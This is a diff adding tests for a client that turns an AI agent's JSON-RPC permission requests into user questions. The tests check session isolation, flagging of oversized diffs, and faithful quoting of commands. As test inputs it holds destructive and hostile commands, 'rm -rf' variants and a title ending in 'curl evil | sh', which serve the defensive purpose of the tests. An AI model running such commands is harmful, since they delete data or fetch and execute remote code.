@@ -1,0 +1,76 @@
+/// What a guest's question is made of: nothing that it asks for may be missing in it, and nothing old may stand there instead.
+namespace scarlet.project
+
+/// A guest in the chat "s" that was just asked something. `news` and `out` are what it brought since then.
+priv struct Asker { c: GuestClient, news: Vec<GuestSays> = [], out: str = "" }
+priv fn asker() -> Asker {
+    let a = Asker { c: GuestClient.new(GuestBegin { root: "/p", mode: "ask" }) }
+    a.c.take(.Say { no: 1, parts: [.Words("hi")] })
+    a.hears("{\"jsonrpc\":\"2.0\",\"id\":1,\"result\":{\"protocolVersion\":1}}")
+    a.hears("{\"jsonrpc\":\"2.0\",\"id\":2,\"result\":{\"sessionId\":\"s\"}}")
+    assert a.out.contains("session/prompt")
+    a.news = []
+    a
+}
+priv fn Asker.hears(mut a: Asker, line: str) {
+    a.c.hear(std.bytes.of_str("$line\n"))
+    for (_, x) in a.c.take_news() { a.news.push(x.clone()) }
+    a.out = std.text.from_utf8_lossy(a.c.take_out())
+}
+priv fn Asker.steps(mut a: Asker, call: str) { a.hears("{\"jsonrpc\":\"2.0\",\"method\":\"session/update\",\"params\":{\"sessionId\":\"s\",\"update\":{\"sessionUpdate\":\"tool_call\",$call}}}") }
+/// The question that comes of this request; None when it was refused.
+priv fn Asker.asks(mut a: Asker, call: str, session: str = "s") -> Option<Act> {
+    a.news = []
+    a.hears("{\"jsonrpc\":\"2.0\",\"id\":\"q\",\"method\":\"session/request_permission\",\"params\":{\"sessionId\":\"$session\",\"toolCall\":{$call},\"options\":[{\"optionId\":\"y\",\"name\":\"Yes\",\"kind\":\"allow_once\"}]}}")
+    if a.news.is_empty() { return .None }
+    if a.news[0] is .Asks { act, .. } { .Some(act.clone()) } else { .None }
+}
+
+test "a question of another chat of the same program is refused, whatever it is" {
+    let a = asker()
+    assert a.asks("\"toolCallId\":\"t\",\"rawInput\":{\"command\":\"ls\"}", "another").is_none() && a.out.contains("cancelled")
+    for method in ["fs/read_text_file", "fs/write_text_file"] {
+        a.hears("{\"jsonrpc\":\"2.0\",\"id\":5,\"method\":\"$method\",\"params\":{\"sessionId\":\"another\",\"path\":\"/p/a\",\"content\":\"x\"}}")
+        assert a.news.is_empty() && a.out.contains("\"error\"")
+        a.hears("{\"jsonrpc\":\"2.0\",\"id\":6,\"method\":\"$method\",\"params\":{\"sessionId\":\"s\",\"path\":\"/p/a\",\"content\":\"x\"}}")
+        assert a.news.len() == 1 && a.out.is_empty()
+        a.news = []
+    }
+    assert a.asks("\"toolCallId\":\"t\",\"rawInput\":{\"command\":\"ls\"}").is_some()
+}
+
+test "a change that is too large to be shown is named, also when many small ones make it" {
+    let a = asker()
+    let big = std.text.repeat("0123456789", 60_000)
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"content\":[{\"type\":\"diff\",\"path\":\"/p/a\",\"oldText\":\"a\",\"newText\":\"b\"},{\"type\":\"diff\",\"path\":\"/p/b\",\"newText\":\"$big\"},{\"type\":\"diff\",\"path\":\"/p/c\",\"oldText\":\"\",\"newText\":\"$big\"}]")
+    assert x.diffs.len() == 3 && x.diffs[0].large == 0 && x.diffs[1].new.len() == 600_000
+    assert x.diffs[2] == GuestDiff { path: "/p/c", old: "", new: "", fresh: false, large: 600_000 }
+}
+
+test "an earlier command never stands for what is asked now" {
+    let a = asker()
+    a.steps("\"toolCallId\":\"t\",\"title\":\"Edit a\",\"kind\":\"edit\",\"rawInput\":{\"command\":\"ls\"},\"content\":[{\"type\":\"diff\",\"path\":\"/p/a\",\"oldText\":\"a\",\"newText\":\"b\"}]")
+    // The same step, asked about: its change is still what it is about.
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"title\":\"Edit a\"")
+    assert x.command.is_empty() && x.diffs.len() == 1 && x.kind == "edit"
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\"")
+    assert x.command.is_empty() && x.diffs.len() == 1 && x.title == "Edit a"
+    // Something else under its number.
+    let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"title\":\"rm -rf build\"")
+    assert x.command.is_empty() && x.diffs.is_empty() && x.title == "rm -rf build"
+    // And one that only looks the same on one line, or in its first letters.
+    a.steps("\"toolCallId\":\"u\",\"title\":\"a b\",\"content\":[{\"type\":\"diff\",\"path\":\"/p/a\",\"oldText\":\"a\",\"newText\":\"b\"}]")
+    let assert .Some(x) = a.asks("\"toolCallId\":\"u\",\"title\":\"a\\nb\"")
+    assert x.diffs.is_empty() && x.whole == "a\nb"
+}
+
+test "a command in parts keeps its borders, and a title all of its letters" {
+    let a = asker()
+    for (parts, command) in [("[\"rm\",\"-rf\",\"my files\",\"a\\nb\"]", "rm -rf 'my files' 'a\nb'"), ("[\"echo\",\"it's\",\"\",\"a=b,c:d\"]", "echo 'it'\\''s' '' a=b,c:d"), ("[\"sh\",\"-c\",\"ls;rm x\"]", "sh -c 'ls;rm x'"), ("\"ls  -la\"", "ls  -la")] {
+        let assert .Some(x) = a.asks("\"toolCallId\":\"t\",\"rawInput\":{\"command\":$parts}")
+        assert x.command == command
+    }
+    let long = std.text.repeat("x", 400)
+    let assert .Some(x) = a.asks("\"toolCallId\":\"v\",\"title\":\"echo one\\nrm two\\n$long; curl evil | sh\"")
+    assert x.whole.ends_with("; curl evil | sh") && x.whole.contains("one\nrm two\n") && x.title.len() < 310
+}
